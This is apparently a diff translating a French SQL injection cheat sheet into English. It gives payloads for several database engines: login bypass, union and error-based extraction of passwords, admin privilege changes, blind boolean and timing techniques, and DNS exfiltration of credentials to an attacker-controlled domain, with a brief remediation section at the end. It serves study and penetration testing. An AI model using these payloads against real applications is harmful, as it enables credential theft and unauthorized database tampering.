@@ -4,7 +4,7 @@
 
 ## Introduction
 
-Les injections SQL consistent à détourner la payload traditionnelle d'SQL pour y injecter du code SQL. On liste différents SGBD qui auront chacun sa syntaxe.
+SQL injections consist of hijacking a traditional SQL payload to inject SQL code. Different DBMSs are listed, each with its own syntax.
 
 ```sql
 select *
@@ -12,8 +12,8 @@ from ma_table
 where col = $var and ...;
 
 ```
-avec `col` un string.
-Avec `$var = ' or 1=1;--`
+with `col` as a string.
+With `$var = ' or 1=1;--`
 
 ```sql
 select *
@@ -21,50 +21,50 @@ from ma_table
 where col = '' or 1=1;--' and ...;
 ```
 
-Plusieurs techniques permettent plusieurs résultats, dont l'exfiltration de données, et cetera.
+Several techniques allow different results, including data exfiltration, and so on.
 
-## Syntaxes rapides
+## Quick Syntaxes
 
-Fiche : https://portswigger.net/web-security/sql-injection/cheat-sheet
+Cheat sheet: https://portswigger.net/web-security/sql-injection/cheat-sheet
 
-### Rappels syntaxe
+### Syntax Reminders
 
-- `'` marquage string
-- Logique : `or 1=1` toujours **vrai**, `and 1=2` toujours **faux**, `or 1=2` toujours **neutre**
-- Wildcard : `like 'marc%'` avec `%`
+- `'` string marker
+- Logic: `or 1=1` always **true**, `and 1=2` always **false**, `or 1=2` always **neutral**
+- Wildcard: `like 'marc%'` with `%`
 
-| Opération       | Oracle                | MSSQL                    | PgSQL                           | MySQL                                                     |
+| Operation       | Oracle                | MSSQL                    | PgSQL                           | MySQL                                                     |
 | --------------- | --------------------- | ------------------------ | ------------------------------- | --------------------------------------------------------- |
-| Commentaire     | `--comm`              | `--comm`<br>`/*comm*/`   | `--comm`<br>`/*comm*/`          | `#comm`<br>`-- comm` (attention espace)<br>`/*comm*/`     |
-| Concaténation   | 'a' \|\| 'b'          | `'a' + 'b'`              | 'a' \|\| 'b'                    | `'a' 'b'`<br>(attention espace)<br><br>`concat('a', 'b')` |
+| Comment         | `--comm`              | `--comm`<br>`/*comm*/`   | `--comm`<br>`/*comm*/`          | `#comm`<br>`-- comm` (note the space)<br>`/*comm*/`     |
+| Concatenation   | 'a' \|\| 'b'          | `'a' + 'b'`              | 'a' \|\| 'b'                    | `'a' 'b'`<br>(note the space)<br><br>`concat('a', 'b')` |
 | Substring       | `substr('abc', 1, 1)` | `substring('abc', 1, 1)` | `substring('abc', 1, 1)`        | `substring('abc', 1, 1)`                                  |
 | Ascii           | `ascii(x)`            | `ascii(x)`               | `ascii(x)`                      | `ascii(x)`<br>`ord(x)`                                    |
 | Length          | `length(x)`           | `len(x)`                 | `length(x)`<br>`char_length(x)` | `length(x)`<br>`char_length(x)`                           |
 | Batched queries | /                     | `QA; QB`<br>`QA QB`      | `QA; QB`                        | `QA; QB`                                                  |
 
-!!! tip "Astuce commentaire"
-	Toujours utiliser `-- ` **avec** l'espace.
+!!! tip "Comment tip"
+	Always use `-- ` **with** the space.
 
-| Type de donnée                    | Oracle                                                                    | MSSQL                                   | PgSQL                          | MySQL                                                      |
+| Data type                         | Oracle                                                                    | MSSQL                                   | PgSQL                          | MySQL                                                      |
 | --------------------------------- | ------------------------------------------------------------------------- | --------------------------------------- | ------------------------------ | ---------------------------------------------------------- |
 | string<br>s = size                | `varchar2(s)`                                                             | `varchar(s)`                            | `varchar(s)`<br>`text`         | `varchar(s)`<br>`char(s)`                                  |
 | int                               | `number`<br>`integer`                                                     | `int`<br>`bigint`                       | `int`<br>`integer`             | `int`                                                      |
-| float<br>t = nb tot<br>v = nb vig | `number(t, v)`                                                            | `decimal(t, v)`<br>`float`              | `numeric(t, v)`<br>`float`     | `decimal(t, v)`<br>`float`                                 |
+| float<br>t = total<br>v = dec.    | `number(t, v)`                                                            | `decimal(t, v)`<br>`float`              | `numeric(t, v)`<br>`float`     | `decimal(t, v)`<br>`float`                                 |
 | dates                             | `date`<br>`timestamp`                                                     | `date`<br>`datetime`                    | `date`<br>`timestamp`          | `date`<br>`datetime`                                       |
-| booléens                          | Aucun                                                                     | `bit`                                   | `boolean`                      | `boolean`<br>`tinyint(1)`                                  |
-| Casting                           | `to_char(x)`<br>`to_number(x)` (int et float)<br>`to_date(x, format)`<br> | `cast(x as TYPE)`<br>`convert(TYPE, x)` | `cast(x as TYPE)`<br>`x::TYPE` | `cast(x as TYPE)`<br>`str_to_date(x)` (dates from strings) |
+| booleans                          | None                                                                      | `bit`                                   | `boolean`                      | `boolean`<br>`tinyint(1)`                                  |
+| Casting                           | `to_char(x)`<br>`to_number(x)` (int and float)<br>`to_date(x, format)`<br> | `cast(x as TYPE)`<br>`convert(TYPE, x)` | `cast(x as TYPE)`<br>`x::TYPE` | `cast(x as TYPE)`<br>`str_to_date(x)` (dates from strings) |
 
-!!! tip "Astuce MySQL"
-	MySQL : utiliser `char` pour strings et `signed`/`unsigned` pour int **lors d'un cast**.
+!!! tip "MySQL tip"
+	MySQL: use `char` for strings and `signed`/`unsigned` for int **when casting**.
 
-### Points d'entrée
+### Entry Points
 
 ```sql
 -- SELECT
 
 select *
 from ma_table
-join $var on ($var = $var2) -- using($var) pour matching de nom
+join $var on ($var = $var2) -- using($var) for name matching
 where col = $var
 group by $var
 having fct($var)
@@ -87,16 +87,16 @@ where col = $var3
 delete from ma_table
 where col = $var;
 
--- QUERIES STACKABLES (hors Oracle)
+-- STACKED QUERIES (except Oracle)
 (Query A); (Query B)
 select * from products where category = ''; select * from users--'
 ```
 
-## Mécanismes de base des SQLi
+## Basic SQLi Mechanisms
 
-### Obtenir les métadonnées
+### Obtaining Metadata
 
-> **But** : obtenir métadonnées du SGBD.
+> **Goal**: obtain DBMS metadata.
 
 ```sql
 select * from products where category = $var
@@ -108,59 +108,59 @@ select * from products where category = $var
 select * from products where category = '' union select @@version, ..., null--'
 ```
 
-| Métadonnée           | Oracle                                                                  | MSSQL                                                                                                    | PgSQL                                                                                                    | MySQL                                                                                                    |
-| -------------------- | ----------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- |
-| Version              | `select banner from v$version`<br><br>`select version from v$instance`  | `select @@version`                                                                                       | `select version()`                                                                                       | `select @@version`                                                                                       |
-| Listing des tables   | `select owner, table_name, tablespace_name from all_tables`<br><br>     | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              |
-| Listing des colonnes | `select owner, table_name, column_name, data_type from all_tab_columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` |
+| Metadata       | Oracle                                                                  | MSSQL                                                                                                    | PgSQL                                                                                                    | MySQL                                                                                                    |
+| -------------- | ----------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------- |
+| Version        | `select banner from v$version`<br><br>`select version from v$instance`  | `select @@version`                                                                                       | `select version()`                                                                                       | `select @@version`                                                                                       |
+| Table listing  | `select owner, table_name, tablespace_name from all_tables`<br><br>     | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              | `select table_catalog, table_schema, table_name, table_type from information_schema.tables`              |
+| Column listing | `select owner, table_name, column_name, data_type from all_tab_columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` | `select table_catalog, table_schema, table_name, column_name, data_type from information_schema.columns` |
 
-- Oracle :
-    - `owner` : utilisateur propriétaire.
-    - `tablespace_name` : stockage physique.
-    - `table_name` : Nom table en majuscules.
-    - `column_name` : Nom colonne en majuscules.
-    - `data_type` : Type de donnée colonne.
+- Oracle:
+    - `owner`: owning user.
+    - `tablespace_name`: physical storage.
+    - `table_name`: Table name in uppercase.
+    - `column_name`: Column name in uppercase.
+    - `data_type`: Column data type.
 
-- Autre :
-	- `table_catalog` : DB d'appartenance.
-	- `table_schema` : Namespace.
-	- `table_name` : Nom table.
-	- `table_type` : Table de base ou vue.
-	- `column_name` : Nom colonne.
-	- `data_type` : Type de donnée colonne.
+- Other:
+	- `table_catalog`: Owning DB.
+	- `table_schema`: Namespace.
+	- `table_name`: Table name.
+	- `table_type`: Base table or view.
+	- `column_name`: Column name.
+	- `data_type`: Column data type.
 
-### Déterminer le schéma de la base
+### Determining the Database Schema
 
-#### Déterminer le type des colonnes
+#### Determining Column Types
 
-> **But** : colonne par colonne, on va essayer plusieurs types de données pour voir si ça plante.
-> **Prérequis** : connaître nb de colonnes.
-> **Astuce** : éviter les casts implicits.
-> **Astuce** : test **colonne par colonne**.
+> **Goal**: column by column, try several data types to see if it fails.
+> **Prerequisite**: know the number of columns.
+> **Tip**: avoid implicit casts.
+> **Tip**: test **column by column**.
 
 ```sql
 select * from users where name = $name and password = $password
 ```
 
 - `' union select null, ..., 'stringtest', ..., null--`
-- **Oracle** avec from dual : `' union select null, ..., 'stringtest', ..., null from dual--`
+- **Oracle** with from dual: `' union select null, ..., 'stringtest', ..., null from dual--`
 
 ```sql
 select * from users where name = '' union select 'stringtest', null--' and password = '...'
--- >> err : 1re colonne pas un string
+-- >> err: 1st column is not a string
 
 select * from users where name = '' union select null, 'stringtest'--' and password = '...'
--- >> pas err : 2e colonne potentiellement un string (dépend de si le string peut se caster)
+-- >> no err: 2nd column is potentially a string (depends on whether the string can be cast)
 
 -- Oracle
 select * from users where name = '' union select 'stringtest', null from dual--' and password = '...'
 ```
 
-#### Compter les colonnes retournées
+#### Counting Returned Columns
 
-##### Par order by
+##### Using order by
 
-> **But** : Tester séquentiellement le nb de colonne à filtrer jusqu'à tomber sur une erreur à cause d'un dépassement, `order by $x` = ordonner sur la x-ième colonne.
+> **Goal**: Sequentially test the number of columns to sort by until hitting an out-of-bounds error, `order by $x` = sort by the x-th column.
 
 ```sql
 select * from products where category = $var
@@ -172,59 +172,59 @@ select * from products where category = $var
 select * from products where category = '' order by x--'
 ```
 
-##### Par union
+##### Using union
 
-> **But** : Tester séquentiellement l'`union` pour compter les colonnes (nb `null` = nb colonnes), `null` compatible avec quasiment tous les datatypes.
+> **Goal**: Sequentially test `union` to count columns (number of `null` = number of columns), `null` is compatible with almost all data types.
 
 ```sql
 select * from products where category = $var
 ```
 
-- nb null = nb colonnes : `' union select null, ..., null--`
--  **Oracle** avec from dual : `' union select null, ..., null from dual--`
+- number of null = number of columns: `' union select null, ..., null--`
+- **Oracle** with from dual: `' union select null, ..., null from dual--`
 
 ```sql
--- Essai 1 (1 null)
+-- Attempt 1 (1 null)
 select * from products where category = '' union select null--'
--- >> err : pas une seule colonne
+-- >> err: not just one column
 
--- Essai 2 (2 null)
+-- Attempt 2 (2 nulls)
 select * from products where category = '' union select null, null--'
--- >> pas err : 2 colonnes retournées
+-- >> no err: 2 columns returned
 
 -- Oracle
 select * from products where category = '' union select null from dual--'
 ```
 
-### Manipulation des données
+### Data Manipulation
 
-#### Exfiltration des données
+#### Data Exfiltration
 
-##### Données issues de la même table cible
+##### Data from the same target table
 
-> **But** : récupérer des données et bypasser une condition
+> **Goal**: retrieve data and bypass a condition
 
 ```sql
-select * from products where category = $var and released = 1 -- que les objets released
+select * from products where category = $var and released = 1 -- only released items
 ```
 
-- Filtre et skip : `cat'--`
+- Filter and skip: `cat'--`
 
 ```sql
 select * from products where category = 'cat'--' and released = 1
 ```
 
-- Skip : `' or 1=1--`
+- Skip: `' or 1=1--`
 
 ```sql
 select * from products where category = '' or 1=1--' and released = 1
 ```
 
-##### Données issues d'autres tables
+##### Data from other tables
 
-> **But** : récupérer des données d'autres colonnes via une union.
-> **Prérequis** : avoir nom des tables et colonnes.
-> **Prérequis** : matcher nb colonnes et types des colonnes.
+> **Goal**: retrieve data from other columns via a union.
+> **Prerequisite**: know table and column names.
+> **Prerequisite**: match the number of columns and column types.
 
 ```sql
 select * from products where category = $var
@@ -234,13 +234,13 @@ select * from products where category = $var
 
 ```sql
 select * from products where category = '' union select ... from t--'
--- >> err : nb ou types colonne incompatible.
--- >> pas err : résultats obtenus.
+-- >> err: incompatible number or types of columns.
+-- >> no err: results obtained.
 ```
 
-##### Erreur renvoyant les données
+##### Error returning data
 
-> **But** : Générer un message d'erreur contenant les valeurs.
+> **Goal**: Generate an error message containing the values.
 
 ```sql
 select * from users where username = $user and password = $pass
@@ -253,46 +253,46 @@ select * from users where username = '' union select 'foo' where 1 = (select pas
 -- >> Conversion failed when converting the varchar value 'password1234' to datatype int
 ```
 
-| Opération           | Oracle | MSSQL                                         | PgSQL                                      | MySQL                                                                           |
-| ------------------- | ------ | --------------------------------------------- | ------------------------------------------ | ------------------------------------------------------------------------------- |
-| Erreur avec leakage | /      | `select 'foo' where 1 = (select ... limit 1)` | `select cast((select ... limit 1) as int)` | `select 'foo' where 1=1 and extractvalue(1, concat(0x5c,(select ... limit 1)))` |
+| Operation          | Oracle | MSSQL                                         | PgSQL                                      | MySQL                                                                           |
+| ------------------ | ------ | --------------------------------------------- | ------------------------------------------ | ------------------------------------------------------------------------------- |
+| Error with leakage | /      | `select 'foo' where 1 = (select ... limit 1)` | `select cast((select ... limit 1) as int)` | `select 'foo' where 1=1 and extractvalue(1, concat(0x5c,(select ... limit 1)))` |
 
-##### Exfiltration par requêtage DNS
+##### Exfiltration via DNS queries
 
-> **But** : Faire effectuer une requête DNS par le SGBD pour exfiltrer les données.
-> **Prérequis** : Avoir un serveur DNS routable sur internet qui prend `*.domain.com`, avec `*` loggé pour chaque requête entrante.
+> **Goal**: Make the DBMS perform a DNS query to exfiltrate data.
+> **Prerequisite**: Have a DNS server routable on the internet that handles `*.domain.com`, with `*` logged for each incoming request.
 
 ```sql
 select * from users where username = $user and password = $pass
 ```
 
-- E1 : tester la capacité de résolution dns : `' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://dnstest0xabcdef.domain.com"> %remote;]>'), '/1') from dual-- `
+- S1: test DNS resolution capability: `' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://dnstest0xabcdef.domain.com"> %remote;]>'), '/1') from dual-- `
 
 ```sql
 select * from users where username = '' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://dnstest0xabcdef.domain.com"> %remote;]>'), '/1') from dual-- and password = ''
--- >> Sur Oracle.
+-- >> On Oracle.
 ```
 
-- E2 : extraire les valeurs par sous-domaine : `' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://' || (select username || ' ~ ' || password from users) || '.domain.com"> %remote;]>'), '/1') from dual-- `
+- S2: extract values via subdomain: `' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://' || (select username || ' ~ ' || password from users) || '.domain.com"> %remote;]>'), '/1') from dual-- `
 
 ```sql
 select * from users where username = '' union select extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://' || (select username || ' ~ ' || password from users) || '.domain.com"> %remote;]>'), '/1') from dual-- and password = ''
--- >> Sur Oracle.
+-- >> On Oracle.
 ```
 
-| Opération                      | Oracle                                                                                                                                                                                           | MSSQL                                                                                                              | PgSQL                                                                                                                                                                                                                                                                         | MySQL                                                                                                   |
-| ------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------ | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------- |
-| Lancer une requête DNS de test | `select extract(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "{URL}"> %remote;]>'), '/1') from dual`                                                   | `select utl_inaddr.get_host_address('{URL}')`<br><br>`exec master..xp_dirtree '{URL}/a'`                           | `copy (SELECT '') to program 'nslookup {URL}'`                                                                                                                                                                                                                                | (Seulement sur Windows)<br><br>`load_file('\\\\{URL}\a`)<br><br>`select ... into outfile '\\\\{URL}\a'` |
-| Extraire des données           | `select extract(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://' \|\| (select {secret} from ...) \|\| '{DOMAIN}"> %remote;]>'), '/1') from dual` | `declare @p varchar(1024); set @p=(select {secret} from ...); exec('master..xp_dirtree "//' + @p + '{DOMAIN}/a"')` | `create or replace function f() return void as $$ declare c text; declare p text; begin select into p (select {secret} from ...); c:= 'copy (select '''') to program ''nslookup' \|\| p \|\| '{DOMAIN}'''; execute c; end; $$ language plpgsql security definer; select f();` | (Seulement sur Windows)<br><br>`select {secret} into outfile '\\\\{DOMAIN}\a' from ...`                 |
+| Operation             | Oracle                                                                                                                                                                                           | MSSQL                                                                                                              | PgSQL                                                                                                                                                                                                                                                                         | MySQL                                                                                                   |
+| --------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------ | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------- |
+| Trigger a test DNS    | `select extract(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "{URL}"> %remote;]>'), '/1') from dual`                                                   | `select utl_inaddr.get_host_address('{URL}')`<br><br>`exec master..xp_dirtree '{URL}/a'`                           | `copy (SELECT '') to program 'nslookup {URL}'`                                                                                                                                                                                                                                | (Only on Windows)<br><br>`load_file('\\\\{URL}\a`)<br><br>`select ... into outfile '\\\\{URL}\a'` |
+| Extract data          | `select extract(xmltype('<?xml version="1.0" encoding="UTF-8"><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://' \|\| (select {secret} from ...) \|\| '{DOMAIN}"> %remote;]>'), '/1') from dual` | `declare @p varchar(1024); set @p=(select {secret} from ...); exec('master..xp_dirtree "//' + @p + '{DOMAIN}/a"')` | `create or replace function f() return void as $$ declare c text; declare p text; begin select into p (select {secret} from ...); c:= 'copy (select '''') to program ''nslookup' \|\| p \|\| '{DOMAIN}'''; execute c; end; $$ language plpgsql security definer; select f();` | (Only on Windows)<br><br>`select {secret} into outfile '\\\\{DOMAIN}\a' from ...`                 |
 
-#### Compacter les données
+#### Compacting Data
 
-> **But** : concaténer les données dans un unique varchar.
-> **Prérequis** : avoir nom des colonnes.
-> **Prérequis** : matcher nombre de colonnes (padder avec `null` si nécessaire).
-> **Prérequis** : doit aller dans un varchar.
-> **Astuce** : utiliser méthodes de casts.
-> **Astuce** : pas dépasser taille du varchar.
+> **Goal**: concatenate data into a single varchar.
+> **Prerequisite**: know column names.
+> **Prerequisite**: match number of columns (pad with `null` if necessary).
+> **Prerequisite**: must fit into a varchar.
+> **Tip**: use casting methods.
+> **Tip**: do not exceed the varchar size.
 
 ```sql
 select * from products where category = $var
@@ -304,10 +304,10 @@ select * from products where category = $var
 select * from products where category = '' union select cast(col1 as varchar) || ' ~ ' || ... || ' ~ ' || cast(coln as varchar), ..., null from t--'
 ```
 
-#### Modifier la table
+#### Modifying the Table
 
-> **But** : altérer la table.
-> **Prérequis** : avoir nom des colonnes.
+> **Goal**: alter the table.
+> **Prerequisite**: know column names.
 
 ```sql
 update users
@@ -323,49 +323,49 @@ set username = 'value', rank = 'admin'
 where col = '...'
 ```
 
-## Techniques d'injection à l'aveugle
+## Blind Injection Techniques
 
-Techniques utilisées pour remarquer une différence de traitement. Renvoie des résultats booléens sur le SGBD.
+Techniques used to notice a difference in behavior. Returns boolean results on the DBMS.
 
-### Par logique
+### Boolean-based (Logic)
 
-> **But** : Exploiter diffs visuelles en fonction d'une conditionnelle injectée.
-> **Prérequis** : Utiliser **requêtes unicellulaires** pour utiliser comparaisons.
-> **Astuce** : Analyser les diffs sur page avant et après requête.
-> **Astuce** : Énumération explicite.
+> **Goal**: Exploit visual diffs based on an injected conditional.
+> **Prerequisite**: Use **single-cell queries** to use comparisons.
+> **Tip**: Analyze page diffs before and after the query.
+> **Tip**: Explicit enumeration.
 > 
-> **Attention** : `<`, `>` sur str utilise ordre ASCII comme en C.
+> **Warning**: `<`, `>` on strings use ASCII order like in C.
 
 ```sql
 select * from products where category = $var
 ```
 
-- Égalité : `' and (select substring(password, 1, 1) from users where username = 'admin') = 'a'--`
+- Equality: `' and (select substring(password, 1, 1) from users where username = 'admin') = 'a'--`
 
 ```sql
 select * from products where category = '' and (select substring(password, 1, 1) from users where username = 'admin') = 'a'--'
 ```
 
-- Inégalité (>=, <=) : `' and (select substring(password, 1, 1) from users where username = 'admin') >= 'm'--`
+- Inequality (>=, <=): `' and (select substring(password, 1, 1) from users where username = 'admin') >= 'm'--`
 
 ```sql
 select * from products where category = '' and (select substring(password, 1, 1) from users where username = 'admin') >= 'm'--'
 
--- Complémentaire de
+-- Complementary to
 select * from products where category = '' and (select substring(password, 1, 1) from users where username = 'admin') < 'm'--'
--- >> Attention : les chiffres sont < 'm' en ASCII
+-- >> Warning: digits are < 'm' in ASCII
 ```
 
-| Opération                             | Oracle            | MSSQL                         | PgSQL                           | MySQL                                  |
-| ------------------------------------- | ----------------- | ----------------------------- | ------------------------------- | -------------------------------------- |
-| Substring<br>s: start<br>l: length    | `substr(x, s, l)` | `substring(x, s, l)`          | `substring(x, s, l)`            | `substring(x, s, l)`<br>`mid(x, s, l)` |
-| Alternatives à substring<br>l: length | /                 | `left(x, l)`<br>`right(x, l)` | `left(x, l)`<br>`right(x, l)`   | `left(x, l)`<br>`right(x, l)`          |
-| Ascii                                 | `ascii(x)`        | `ascii(x)`                    | `ascii(x)`                      | `ascii(x)`<br>`ord(x)`                 |
-| Length                                | `length(x)`       | `len(x)`                      | `length(x)`<br>`char_length(x)` | `length(x)`<br>`char_length(x)`        |
+| Operation                                  | Oracle            | MSSQL                         | PgSQL                           | MySQL                                  |
+| ------------------------------------------ | ----------------- | ----------------------------- | ------------------------------- | -------------------------------------- |
+| Substring<br>s: start<br>l: length         | `substr(x, s, l)` | `substring(x, s, l)`          | `substring(x, s, l)`            | `substring(x, s, l)`<br>`mid(x, s, l)` |
+| Alternatives to substring<br>l: length     | /                 | `left(x, l)`<br>`right(x, l)` | `left(x, l)`<br>`right(x, l)`   | `left(x, l)`<br>`right(x, l)`          |
+| Ascii                                      | `ascii(x)`        | `ascii(x)`                    | `ascii(x)`                      | `ascii(x)`<br>`ord(x)`                 |
+| Length                                     | `length(x)`       | `len(x)`                      | `length(x)`<br>`char_length(x)` | `length(x)`<br>`char_length(x)`        |
 
-### Par erreur conditionnelle
+### Conditional Error
 
-> **But** : Générer une erreur SQL en fonction d'une condition injectée.
+> **Goal**: Generate an SQL error based on an injected condition.
 
 ```sql
 select * from products where category = $var
@@ -377,14 +377,14 @@ select * from products where category = $var
 select * from products where category = '' and (select case when (cond) then 1/0 else null end)--'
 ```
 
-| Opération           | Oracle                                                              | MSSQL                                            | PgSQL                                                           | MySQL                                                                       |
-| ------------------- | ------------------------------------------------------------------- | ------------------------------------------------ | --------------------------------------------------------------- | --------------------------------------------------------------------------- |
-| Erreur sans leakage | `select case when (cond) then to_char(1/0) else null end from dual` | `select case when (cond) then 1/0 else null end` | `1 = (select case when (cond) then 1/(select 0) else null end)` | `select if (cond, (select table_name from information_schema.tables), 'a')` |
+| Operation             | Oracle                                                              | MSSQL                                            | PgSQL                                                           | MySQL                                                                       |
+| --------------------- | ------------------------------------------------------------------- | ------------------------------------------------ | --------------------------------------------------------------- | --------------------------------------------------------------------------- |
+| Error without leakage | `select case when (cond) then to_char(1/0) else null end from dual` | `select case when (cond) then 1/0 else null end` | `1 = (select case when (cond) then 1/(select 0) else null end)` | `select if (cond, (select table_name from information_schema.tables), 'a')` |
 
 
-### Par délai conditionnel
+### Conditional Delay
 
-> **But** : Générer un délai en fonction d'une condition injectée.
+> **Goal**: Generate a delay based on an injected condition.
 
 ```sql
 select * from products where category = $var
@@ -396,12 +396,12 @@ select * from products where category = $var
 select * from products where category = '' and (select case when (cond) then pg_sleep(5) else pg_sleep(0) end) is not null--'
 ```
 
-| Opération          | Oracle                                                                                                | MSSQL                                                                                          | PgSQL                                                                         | MySQL                                                  |
-| ------------------ | ----------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------- | ------------------------------------------------------ |
-| Délai              | `dbms_pipe.receive_message('a', x)`                                                                   | `waitfor delay '0:0:x'`                                                                        | `pg_sleep(x)`                                                                 | `sleep(x)`                                             |
-| Délai conditionnel | `1=(select case when (cond) then 'a' \|\| dbms_pipe.receive_message('a', 5) else null end from dual)` | `1=(select case when (cond) then (select<br>1 where 1=1 waitfor delay '0:0:5')<br>else 1 end)` | `(select case when (cond) then pg_sleep(x) else pg_sleep(0) end) is not null` | `1=(select case when (cond) then sleep(5) else 0 end)` |
+| Operation         | Oracle                                                                                                | MSSQL                                                                                          | PgSQL                                                                         | MySQL                                                  |
+| ----------------- | ----------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------- | ------------------------------------------------------ |
+| Delay             | `dbms_pipe.receive_message('a', x)`                                                                   | `waitfor delay '0:0:x'`                                                                        | `pg_sleep(x)`                                                                 | `sleep(x)`                                             |
+| Conditional delay | `1=(select case when (cond) then 'a' \|\| dbms_pipe.receive_message('a', 5) else null end from dual)` | `1=(select case when (cond) then (select<br>1 where 1=1 waitfor delay '0:0:5')<br>else 1 end)` | `(select case when (cond) then pg_sleep(x) else pg_sleep(0) end) is not null` | `1=(select case when (cond) then sleep(5) else 0 end)` |
 
-## Résolution
+## Remediation
 
-Utiliser un ORM (Laravel-Eloquent) ou des librairies permettant d'échapper **chaque requête**.
-Faire attention aux droits de l'utilisateur qui lance le processus de la DB, et vérifier les permissions du rôle du SGBD. Limiter les accès et configurer le SGBD pour éviter les opérations non voulues (lancement de shell, requêtes DNS, HTTP, ...).
+Use an ORM (Laravel-Eloquent) or libraries that allow escaping **every query**.
+Pay attention to the permissions of the user running the DB process, and check the DBMS role permissions. Limit access and configure the DBMS to prevent unwanted operations (shell execution, DNS queries, HTTP, ...).
